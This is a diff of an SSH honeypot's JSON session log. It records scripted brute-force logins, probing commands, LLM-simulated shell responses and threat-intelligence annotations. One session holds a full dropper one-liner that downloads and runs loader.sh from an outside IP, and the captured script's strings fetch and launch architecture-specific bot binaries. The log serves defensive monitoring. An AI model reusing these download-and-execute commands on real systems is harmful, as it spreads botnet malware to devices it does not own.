@@ -1,5 +1,682 @@
 [
   {
+    "SessionId": "886944d32a0942bd",
+    "StartedAt": "2026-12-25T20:05:07.0528115Z",
+    "EndedAt": "2026-12-25T20:05:08.2922782Z",
+    "DurationSeconds": 1.24,
+    "RemoteEndpoint": "80.94.92.69:41780",
+    "RemoteIp": "80.94.92.69",
+    "Username": "admin",
+    "ClientVersion": "SSH-2.0-paramiko_5.1.0",
+    "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "admin",
+        "Password": "admin",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 4,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-25T20:05:07.7335448Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-25T20:05:07.0528115Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:07.7335448Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Username": "admin",
+          "AuthMethod": "password",
+          "Password": "admin",
+          "ConnectionAttemptNumber": 4,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:07.9695114Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-paramiko_5.1.0",
+          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
+          "State": "ExecOpened",
+          "DurationSeconds": 0.9166999,
+          "TimeToCompromiseMs": 916
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:07.9899647Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "ExchangeId": "886944d32a0942bd:000001",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Username": "admin",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "cd /tmp 2\u003E/dev/null || cd /var/run 2\u003E/dev/null || cd /dev/shm 2\u003E/dev/null || cd /var/tmp 2\u003E/dev/null || cd /mnt 2\u003E/dev/null || cd /root 2\u003E/dev/null || cd /; uname -m; wget -O loader.sh http://23.27.230.7/loader.sh || busybox wget -O loader.sh http://23.27.230.7/loader.sh || curl -o loader.sh http://23.27.230.7/loader.sh || busybox curl -o loader.sh http://23.27.230.7/loader.sh || tftp -g -r loader.sh -l loader.sh 23.27.230.7 || busybox tftp -g -r loader.sh -l loader.sh 23.27.230.7 || tftp -r loader.sh -g 23.27.230.7 || busybox ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh || ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh; if [ -s loader.sh ]; then chmod \u002Bx loader.sh; sh loader.sh ssh; fi",
+          "CommandSequenceLatencyMs": 20,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "PayloadUrls": [
+            "http://23.27.230.7/loader.sh"
+          ],
+          "EgressTargets": [
+            "-O",
+            "-o"
+          ],
+          "SemanticComplexity": 172,
+          "AssetValuePerceptionScore": 26,
+          "MitreAttackTechniques": [
+            "Execution",
+            "Command and Control"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:07.990435Z",
+        "Event": "payload_capture",
+        "Sequence": 8,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "ExchangeId": "886944d32a0942bd:000001",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Url": "http://23.27.230.7/loader.sh",
+          "Status": "captured",
+          "HttpStatusCode": 200,
+          "BytesCaptured": 1821,
+          "Sha256": "8176705fb9388f2334a941f202eec84eff3bef9f41e5c82e2302580fb35af7bb",
+          "Path": "/var/log/funnypot/uploads/886944d3/20261225200508_loader.sh.quarantine",
+          "MetadataPath": "/var/log/funnypot/uploads/886944d3/20261225200508_loader.sh.quarantine.meta.json",
+          "Analysis": {
+            "FileFormat": "Script (#!/bin/sh)",
+            "Summary": "Script (#!/bin/sh) | entropy 5.33 | indicators: shell-execution:/bin/sh, dropper:wget, dropper:curl, tooling:busybox",
+            "MimeType": "text/x-shellscript",
+            "Shebang": "#!/bin/sh",
+            "Entropy": 5.334,
+            "IsExecutable": true,
+            "IsLikelyPackedOrEncrypted": false,
+            "MagicBytesHex": "23212f62696e2f73680a6578706f7274",
+            "NotableStrings": [
+              "wget http://23.27.230.7/$BIN -O $BIN 2\u003E/dev/null || curl -s -o $BIN http://23.27.230.7/$BIN 2\u003E/dev/null || /bin/busybox wget http://23.27.230.7/$BIN -O $BIN 2\u003E/dev/null || busybox wget http://23.27.23",
+              "#!/bin/sh",
+              "cd /tmp 2\u003E/dev/null || cd /var/run 2\u003E/dev/null || cd /dev/shm 2\u003E/dev/null || true",
+              "_SELF=\u0022$(cd \u0022$(dirname \u0022$0\u0022)\u0022 \u0026\u0026 pwd)/$(basename \u0022$0\u0022)\u0022",
+              "[ \u0022$BIN\u0022 = \u0022armv5te\u0022 ] \u0026\u0026 BIN=\u0022bot.armv5te\u0022",
+              "[ \u0022$BIN\u0022 = \u0022armv7-a\u0022 ] \u0026\u0026 BIN=\u0022bot.armv7-a\u0022",
+              "[ \u0022$BIN\u0022 = \u0022aarch64\u0022 ] \u0026\u0026 BIN=\u0022bot.aarch64\u0022",
+              "[ \u0022$BIN\u0022 = \u0022powerpc\u0022 ] \u0026\u0026 BIN=\u0022bot.powerpc\u0022",
+              "export PATH=/usr/sbin:/usr/bin:/sbin:/bin",
+              "[ \u0022$BIN\u0022 = \u0022mipsel\u0022 ] \u0026\u0026 BIN=\u0022bot.mipsel\u0022",
+              "[ \u0022$BIN\u0022 = \u0022x86_64\u0022 ] \u0026\u0026 BIN=\u0022bot.x86_64\u0022",
+              "[ \u0022$BIN\u0022 = \u0022armv6\u0022 ] \u0026\u0026 BIN=\u0022bot.armv6\u0022",
+              "[ \u0022$BIN\u0022 = \u0022mips\u0022 ] \u0026\u0026 BIN=\u0022bot.mips\u0022",
+              "[ \u0022$BIN\u0022 = \u0022x86\u0022 ] \u0026\u0026 BIN=\u0022bot.x86\u0022",
+              "i686|i586|i486|i386) BIN=\u0022x86\u0022 ;;",
+              "armv7l|armv7*) BIN=\u0022armv7-a\u0022 ;;",
+              "aarch64|arm64) BIN=\u0022aarch64\u0022 ;;",
+              "mipsel|mipsle) BIN=\u0022mipsel\u0022 ;;",
+              "x86_64|amd64) BIN=\u0022x86_64\u0022 ;;",
+              "armv6l|armv6*) BIN=\u0022armv6\u0022 ;;",
+              "powerpc|ppc) BIN=\u0022powerpc\u0022 ;;",
+              "chmod 777 $BIN; ./$BIN \u0022$@\u0022 \u0026",
+              "rm -rf $BIN; rm -rf \u0022$_SELF\u0022",
+              "armv5*) BIN=\u0022armv5te\u0022 ;;",
+              "mips64*) BIN=\u0022mips\u0022 ;;",
+              "mips) BIN=\u0022mips\u0022 ;;",
+              "ARCH=$(uname -m)",
+              "case \u0022$ARCH\u0022 in",
+              "*) exit 1 ;;",
+              "sleep 1",
+              "esac"
+            ],
+            "ExtractedUrls": [
+              "http://23.27.230.7/$BIN",
+              "http://23.27.23"
+            ],
+            "ExtractedIpAddresses": [
+              "23.27.230.7"
+            ],
+            "SuspiciousIndicators": [
+              "shell-execution:/bin/sh",
+              "dropper:wget",
+              "dropper:curl",
+              "tooling:busybox"
+            ]
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:08.0145528Z",
+        "Event": "command_result",
+        "Sequence": 5,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "ExchangeId": "886944d32a0942bd:000001",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Username": "admin",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "cd /tmp 2\u003E/dev/null || cd /var/run 2\u003E/dev/null || cd /dev/shm 2\u003E/dev/null || cd /var/tmp 2\u003E/dev/null || cd /mnt 2\u003E/dev/null || cd /root 2\u003E/dev/null || cd /; uname -m; wget -O loader.sh http://23.27.230.7/loader.sh || busybox wget -O loader.sh http://23.27.230.7/loader.sh || curl -o loader.sh http://23.27.230.7/loader.sh || busybox curl -o loader.sh http://23.27.230.7/loader.sh || tftp -g -r loader.sh -l loader.sh 23.27.230.7 || busybox tftp -g -r loader.sh -l loader.sh 23.27.230.7 || tftp -r loader.sh -g 23.27.230.7 || busybox ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh || ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh; if [ -s loader.sh ]; then chmod \u002Bx loader.sh; sh loader.sh ssh; fi",
+          "Response": "x86_64\r\n--2025-04-09 10:12:00--  http://23.27.230.7/loader.sh\r\nConnecting to 23.27.230.7:80... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: 1024 (1.0K) [text/x-shellscript]\r\nSaving to: \u2018loader.sh\u2019\r\n\r\n     0K .                                                     100%  100M=0s\r\n\r\n2025-04-09 10:12:00 (100 MB/s) - \u2018loader.sh\u2019 saved [1024/1024]",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:08.0353621Z",
+        "Event": "shell_session_end",
+        "Sequence": 6,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-paramiko_5.1.0",
+          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
+          "State": "ExecCompleted",
+          "DurationSeconds": 0.9825527
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T20:05:08.2922782Z",
+        "Event": "session_end",
+        "Sequence": 7,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:41780",
+          "ClientVersion": "SSH-2.0-paramiko_5.1.0",
+          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
+          "State": "Disconnected",
+          "DurationSeconds": 1.2394667
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 916,
+    "CommandCount": 1,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "adaeb493-2d19-4553-8a26-041aeff48051",
+        "ExchangeId": "886944d32a0942bd:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "cd /tmp 2\u003E/dev/null || cd /var/run 2\u003E/dev/null || cd /dev/shm 2\u003E/dev/null || cd /var/tmp 2\u003E/dev/null || cd /mnt 2\u003E/dev/null || cd /root 2\u003E/dev/null || cd /; uname -m; wget -O loader.sh http://23.27.230.7/loader.sh || busybox wget -O loader.sh http://23.27.230.7/loader.sh || curl -o loader.sh http://23.27.230.7/loader.sh || busybox curl -o loader.sh http://23.27.230.7/loader.sh || tftp -g -r loader.sh -l loader.sh 23.27.230.7 || busybox tftp -g -r loader.sh -l loader.sh 23.27.230.7 || tftp -r loader.sh -g 23.27.230.7 || busybox ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh || ftpget -u anonymous -p anonymous 23.27.230.7 loader.sh loader.sh; if [ -s loader.sh ]; then chmod \u002Bx loader.sh; sh loader.sh ssh; fi",
+        "Timestamp": "2026-12-25T20:05:07.9899647Z",
+        "CommandSequenceLatencyMs": 20,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [
+          "http://23.27.230.7/loader.sh"
+        ],
+        "EgressTargets": [
+          "-O",
+          "-o"
+        ],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 172,
+        "AssetValuePerceptionScore": 26,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-25T20:05:08.0145528Z",
+        "Response": "x86_64\r\n--2025-04-09 10:12:00--  http://23.27.230.7/loader.sh\r\nConnecting to 23.27.230.7:80... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: 1024 (1.0K) [text/x-shellscript]\r\nSaving to: \u2018loader.sh\u2019\r\n\r\n     0K .                                                     100%  100M=0s\r\n\r\n2025-04-09 10:12:00 (100 MB/s) - \u2018loader.sh\u2019 saved [1024/1024]",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Command and Control"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution",
+      "Command and Control"
+    ],
+    "PayloadUrls": [
+      "http://23.27.230.7/loader.sh"
+    ],
+    "PersistenceVectors": [],
+    "RiskScore": 52
+  },
+  {
+    "SessionId": "61e47b4f5e2044c6",
+    "StartedAt": "2026-12-25T19:58:57.7963883Z",
+    "EndedAt": "2026-12-25T19:59:00.2915547Z",
+    "DurationSeconds": 2.5,
+    "RemoteEndpoint": "80.94.92.69:39048",
+    "RemoteIp": "80.94.92.69",
+    "Username": "admin",
+    "ClientVersion": "SSH-2.0-Go",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "admin",
+        "Password": "admin",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 3,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-25T19:58:58.9869135Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-25T19:58:57.7963883Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:58.9869135Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "AuthMethod": "password",
+          "Password": "admin",
+          "ConnectionAttemptNumber": 3,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.2951392Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "29b08a4c-8960-4268-a08c-98114f318090",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecOpened",
+          "DurationSeconds": 1.4987509,
+          "TimeToCompromiseMs": 1498
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.3153963Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "29b08a4c-8960-4268-a08c-98114f318090",
+        "ExchangeId": "61e47b4f5e2044c6:000001",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "cat /proc",
+          "CommandSequenceLatencyMs": 20,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 2,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.3348086Z",
+        "Event": "command_result",
+        "Sequence": 5,
+        "ChannelId": "29b08a4c-8960-4268-a08c-98114f318090",
+        "ExchangeId": "61e47b4f5e2044c6:000001",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "cat /proc",
+          "Response": "cat: /proc: Is a directory",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.3544073Z",
+        "Event": "shell_session_end",
+        "Sequence": 6,
+        "ChannelId": "29b08a4c-8960-4268-a08c-98114f318090",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecCompleted",
+          "DurationSeconds": 1.5580322
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.6590589Z",
+        "Event": "shell_session_start",
+        "Sequence": 7,
+        "ChannelId": "bb39e242-d3bf-409b-87dc-97e4662004ec",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecOpened",
+          "DurationSeconds": 1.8626706,
+          "TimeToCompromiseMs": 1862
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.6772411Z",
+        "Event": "command",
+        "Sequence": 8,
+        "ChannelId": "bb39e242-d3bf-409b-87dc-97e4662004ec",
+        "ExchangeId": "61e47b4f5e2044c6:000002",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 1,
+          "Command": "/",
+          "CommandSequenceLatencyMs": 18,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 1,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.6948931Z",
+        "Event": "command_result",
+        "Sequence": 9,
+        "ChannelId": "bb39e242-d3bf-409b-87dc-97e4662004ec",
+        "ExchangeId": "61e47b4f5e2044c6:000002",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 1,
+          "Command": "/",
+          "Response": "bash: /: Is a directory",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:58:59.716057Z",
+        "Event": "shell_session_end",
+        "Sequence": 10,
+        "ChannelId": "bb39e242-d3bf-409b-87dc-97e4662004ec",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecCompleted",
+          "DurationSeconds": 1.9196712
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:59:00.0620075Z",
+        "Event": "shell_session_start",
+        "Sequence": 11,
+        "ChannelId": "23065930-ee2e-435d-aa8e-d8d605d3af13",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecOpened",
+          "DurationSeconds": 2.2656192,
+          "TimeToCompromiseMs": 2265
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:59:00.0909217Z",
+        "Event": "command",
+        "Sequence": 12,
+        "ChannelId": "23065930-ee2e-435d-aa8e-d8d605d3af13",
+        "ExchangeId": "61e47b4f5e2044c6:000003",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 3,
+          "ShellMessageNumber": 1,
+          "Command": "/./",
+          "CommandSequenceLatencyMs": 28,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 1,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:59:00.0913597Z",
+        "Event": "command_result",
+        "Sequence": 13,
+        "ChannelId": "23065930-ee2e-435d-aa8e-d8d605d3af13",
+        "ExchangeId": "61e47b4f5e2044c6:000003",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "MessageNumber": 3,
+          "ShellMessageNumber": 1,
+          "Command": "/./",
+          "Response": "bash: /./: Is a directory",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:59:00.1112598Z",
+        "Event": "shell_session_end",
+        "Sequence": 14,
+        "ChannelId": "23065930-ee2e-435d-aa8e-d8d605d3af13",
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "Username": "admin",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ExecCompleted",
+          "DurationSeconds": 2.3148736
+        }
+      },
+      {
+        "Timestamp": "2026-12-25T19:59:00.2915547Z",
+        "Event": "session_end",
+        "Sequence": 15,
+        "Data": {
+          "RemoteEndpoint": "80.94.92.69:39048",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 2.4951664
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 1498,
+    "CommandCount": 3,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "29b08a4c-8960-4268-a08c-98114f318090",
+        "ExchangeId": "61e47b4f5e2044c6:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "cat /proc",
+        "Timestamp": "2026-12-25T19:58:59.3153963Z",
+        "CommandSequenceLatencyMs": 20,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 2,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-25T19:58:59.3348086Z",
+        "Response": "cat: /proc: Is a directory",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 8,
+        "ChannelId": "bb39e242-d3bf-409b-87dc-97e4662004ec",
+        "ExchangeId": "61e47b4f5e2044c6:000002",
+        "MessageNumber": 2,
+        "ShellMessageNumber": 1,
+        "Command": "/",
+        "Timestamp": "2026-12-25T19:58:59.6772411Z",
+        "CommandSequenceLatencyMs": 18,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 1,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-25T19:58:59.6948931Z",
+        "Response": "bash: /: Is a directory",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 12,
+        "ChannelId": "23065930-ee2e-435d-aa8e-d8d605d3af13",
+        "ExchangeId": "61e47b4f5e2044c6:000003",
+        "MessageNumber": 3,
+        "ShellMessageNumber": 1,
+        "Command": "/./",
+        "Timestamp": "2026-12-25T19:59:00.0909217Z",
+        "CommandSequenceLatencyMs": 28,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 1,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-25T19:59:00.0913597Z",
+        "Response": "bash: /./: Is a directory",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution"
+    ],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 26
+  },
+  {
     "SessionId": "187d6adfa8984d26",
     "StartedAt": "2026-12-25T17:58:58.4139475Z",
     "EndedAt": "2026-12-25T17:58:59.7915815Z",
@@ -1558685,381 +1559362,5 @@
     ],
     "PersistenceVectors": [],
     "RiskScore": 108
-  },
-  {
-    "SessionId": "bf8e13097fd34a81",
-    "StartedAt": "2026-12-03T06:16:01.0246261Z",
-    "EndedAt": "2026-12-03T06:16:33.2178391Z",
-    "DurationSeconds": 32.19,
-    "RemoteEndpoint": "77.239.124.78:31778",
-    "RemoteIp": "77.239.124.78",
-    "Username": "root",
-    "ClientVersion": "SSH-2.0-Go",
-    "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-    "AuthAccepted": true,
-    "AuthAttempts": [
-      {
-        "Username": "root",
-        "Password": "0000",
-        "AuthMethod": "password",
-        "ConnectionAttemptNumber": 14,
-        "Accepted": true,
-        "AcceptanceReason": "harvest_threshold",
-        "Timestamp": "2026-12-03T06:16:02.27514Z"
-      }
-    ],
-    "Timeline": [
-      {
-        "Timestamp": "2026-12-03T06:16:01.0246261Z",
-        "Event": "session_start",
-        "Sequence": 1,
-        "Data": {
-          "RemoteEndpoint": "77.239.124.78:31778",
-          "ClientVersion": "pending",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ConnectionAccepted"
-        }
-      },
-      {
-        "Timestamp": "2026-12-03T06:16:02.27514Z",
-        "Event": "auth_attempt",
-        "Sequence": 2,
-        "Data": {
-          "RemoteEndpoint": "77.239.124.78:31778",
-          "Username": "root",
-          "AuthMethod": "password",
-          "Password": "0000",
-          "ConnectionAttemptNumber": 14,
-          "Accepted": true,
-          "AcceptanceReason": "harvest_threshold"
-        }
-      },
-      {
-        "Timestamp": "2026-12-03T06:16:02.8963213Z",
-        "Event": "shell_session_start",
-        "Sequence": 3,
-        "ChannelId": "82091fe1-5d55-4399-ba92-11d5b62f7693",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.78:31778",
-          "Username": "root",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 1.8716952,
-          "TimeToCompromiseMs": 1871
-        }
-      },
-      {
-        "Timestamp": "2026-12-03T06:16:02.9075199Z",
-        "Event": "command",
-        "Sequence": 4,
-        "ChannelId": "82091fe1-5d55-4399-ba92-11d5b62f7693",
-        "ExchangeId": "bf8e13097fd34a81:000001",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.78:31778",
-          "Username": "root",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "uname -s -v -n -r -m",
-          "CommandSequenceLatencyMs": 11,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "DiscoveryDepthScore": 1,
-          "SemanticComplexity": 6,
-          "AssetValuePerceptionScore": 8,
-          "MitreAttackTechniques": [
-            "Execution",
-            "Discovery"
-          ]
-        }
-      },
-      {
